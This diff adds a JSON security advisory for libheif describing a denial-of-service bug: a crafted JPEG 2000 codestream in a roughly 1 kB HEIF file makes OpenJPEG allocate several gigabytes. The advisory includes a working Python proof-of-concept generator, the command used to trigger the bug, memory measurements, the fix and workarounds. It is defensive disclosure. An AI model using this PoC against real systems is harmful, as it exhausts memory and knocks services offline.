@@ -1,0 +1,63 @@
+{
+  "modified": "2026-10-05T16:41:04Z",
+  "published": "2026-10-05T16:41:04Z",
+  "schema_version": "1.5.0",
+  "id": "GHSA-h4h8-qgvc-m7r2",
+  "details": "### Summary\r\n\r\nA JPEG 2000 image item or sequence sample whose SIZ marker segment declares many tiles and many components makes OpenJPEG allocate several gigabytes inside `opj_read_header()`. libheif called this function before it checked anything, so `heif_security_limits` had no effect. A file of 1357 bytes takes 1.8 GB with 24 components and 4.7 GB with 121 components.\r\n\r\n### Details\r\n\r\nOpenJPEG allocates its coding parameters while it reads the SIZ marker segment (`opj_j2k_read_siz()`): about 8 kB for each tile (`opj_tcp_t` and the codestream index) and 1080 bytes for each component of each tile (`opj_tccp_t`). The number of tiles (up to 65535) and the number of components (up to 16384) both come from the SIZ marker segment, which is 40 + 3 * Csiz bytes long. OpenJPEG has no API to limit these allocations.\r\n\r\nThe decoder plugin (`openjpeg_decode_next_image2()` in `libheif/plugins/decoder_openjpeg.cc`) applied all its checks to the image header that `opj_read_header()` returns: image size, reference grid, memory estimate and the restriction to one or three components. At that point the memory has already been allocated.\r\n\r\nThe check of the reference grid that libheif 1.23.5 does before it calls the plugin (`Decoder_JPEG2000::get_max_coded_image_size()`) does not help. It bounds the number of pixels, and 65535 tiles of one pixel are a reference grid of 255x257. In addition, this check was skipped when libheif could not read the header, for example when other data sits between the SOC marker and the SIZ marker segment. OpenJPEG skips such data and uses the SIZ marker segment that follows. The file that OSS-Fuzz found took this route.\r\n\r\nOpenJPEG frees the memory when reading the header fails, so the allocation is a peak, not a leak. How much of it becomes resident depends on the allocator. The numbers here are for glibc.\r\n\r\nThe behavior of OpenJPEG has been known since 2018 (uclouvain/openjpeg#1111 and uclouvain/openjpeg#1145) and is present in all releases up to 2.5.4.\r\n\r\n### Proof of concept\r\n\r\nThe script writes a HEIF file with one JPEG 2000 image item. The codestream consists only of the SOC marker and a SIZ marker segment with 65535 tiles of one pixel.\r\n\r\n```python\r\n#!/usr/bin/env python3\r\nimport base64, struct, sys\r\n\r\nnum_components = int(sys.argv[1]) if len(sys.argv) \u003e 1 else 24\r\n\r\n# ftyp + meta for a single 'j2k1' item, item data: 1065 bytes at file offset 292\r\nheader = base64.b64decode(\r\n    \"AAAAHGZ0eXBqMmtpAAAAAG1pZjFqMmtpbWlhZgAAAQBtZXRhAAAAAAAAACFoZGxyAAAAAAAAAABw\"\r\n    \"aWN0AAAAAAAAAAAAAAAAAAAAACJpbG9jAAAAAERAAAEAAQAAAAABJAABAAAAAAAABCkAAAAjaWlu\"\r\n    \"ZgAAAAAAAQAAABVpbmZlAgAAAAABAABqMmsxAAAAAA5waXRtAAAAAAABAAAAgGlwcnAAAABhaXBj\"\r\n    \"bwAAACRqMmtIAAAAHGNkZWYAAwAAAAAAAQABAAAAAgACAAAAAwAAABNjb2xybmNseAABAA0ABoAA\"\r\n    \"AAAUaXNwZQAAAAAAAAAgAAAAIAAAAA5waXhpAAAAAAEIAAAAF2lwbWEAAAAAAAAAAQABBIECAwQ=\")\r\n\r\nsiz = struct.pack(\"\u003eHIIIIIIIIH\",\r\n                  0,           # Rsiz\r\n                  255, 257,    # Xsiz, Ysiz\r\n                  0, 0,        # XOsiz, YOsiz\r\n                  1, 1,        # XTsiz, YTsiz\r\n                  0, 0,        # XTOsiz, YTOsiz\r\n                  num_components)\r\nsiz += bytes([7, 1, 1]) * num_components   # 8 bit, no subsampling\r\n\r\ncodestream = b\"\\xff\\x4f\" + b\"\\xff\\x51\" + struct.pack(\"\u003eH\", len(siz) + 2) + siz\r\ncodestream = codestream.ljust(1065, b\"\\x00\")\r\n\r\nwith open(\"poc.heif\", \"wb\") as f:\r\n    f.write(header + struct.pack(\"\u003eI\", 8 + len(codestream)) + b\"mdat\" + codestream)\r\n```\r\n\r\n```\r\npython3 poc.py 24\r\n/usr/bin/time -f \"maxrss=%M KB\" heif-dec poc.heif out.png\r\n```\r\n\r\nPeak resident memory of `heif-dec` (x86-64, glibc, default security limits):\r\n\r\n| Components | OpenJPEG 2.5.0 | OpenJPEG 2.5.4 (git) | patched |\r\n|---|---|---|---|\r\n| 3 | 0.49 GB | not measured | 27 MB |\r\n| 24 | 1.77 GB | 1.93 GB | 27 MB |\r\n| 121 | 4.74 GB | 4.90 GB | 27 MB |\r\n\r\nUnpatched, the decoder returns `Decoder plugin generated an error: opj_read_header()` after the allocation. Patched, libheif returns `Number of components must be 3 or 1` or `JPEG 2000 codestream is too short for its number of tiles` before OpenJPEG is called.\r\n\r\n### Impact\r\n\r\nDenial of service through memory exhaustion. An application that decodes an untrusted HEIF file with a libheif that includes the OpenJPEG decoder (built in or as plugin, for example the package `libheif-plugin-j2kdec`) can be made to allocate several gigabytes with a file of about 1 kB. Depending on the system, the process is killed or other allocations fail. Still images and image sequences are both affected. There is no memory corruption and no disclosure of data.\r\n\r\nBuilds that decode JPEG 2000 with the FFmpeg plugin only are not affected. FFmpeg rejects the PoC with 28 MB of memory.\r\n\r\n**Fix:** The OpenJPEG plugin now reads the SIZ marker segment itself before it calls OpenJPEG. It refuses codestreams with a number of components other than one or three, with more tiles than `max_number_of_tiles`, with more tiles than the codestream can hold (each tile needs at least 14 bytes), and with tiles that need more memory than `max_memory_block_size`. In addition, libheif no longer passes a JPEG 2000 codestream to any decoder plugin when it cannot read its SIZ marker segment.\r\n\r\n**Workarounds:** Remove the OpenJPEG decoder plugin or build libheif with `-DWITH_OpenJPEG_DECODER=OFF`. The security limits do not prevent the allocation.\r\n\r\n### Credits\r\n\r\nFound by OSS-Fuzz scan.",
+  "affected": [
+    {
+      "package": {
+        "ecosystem": "DHI",
+        "name": "imagemagick",
+        "purl": "pkg:dhi/imagemagick"
+      },
+      "ranges": [
+        {
+          "type": "SEMVER",
+          "events": [
+            {
+              "introduced": "1.17.0"
+            },
+            {
+              "fixed": "1.23.6"
+            }
+          ]
+        }
+      ],
+      "database_specific": {
+        "source_ecosystem": "",
+        "source_package": ""
+      }
+    },
+    {
+      "package": {
+        "ecosystem": "dhi",
+        "name": "libheif",
+        "purl": "pkg:dhi/libheif"
+      },
+      "ranges": [
+        {
+          "type": "SEMVER",
+          "events": [
+            {
+              "introduced": "1.17.0"
+            },
+            {
+              "fixed": "1.23.6"
+            }
+          ]
+        }
+      ],
+      "database_specific": {
+        "source_ecosystem": "",
+        "source_package": ""
+      }
+    }
+  ],
+  "references": [
+    {
+      "type": "WEB",
+      "url": "https://github.com/strukturag/libheif/security/advisories/GHSA-h4h8-qgvc-m7r2"
+    }
+  ]
+}
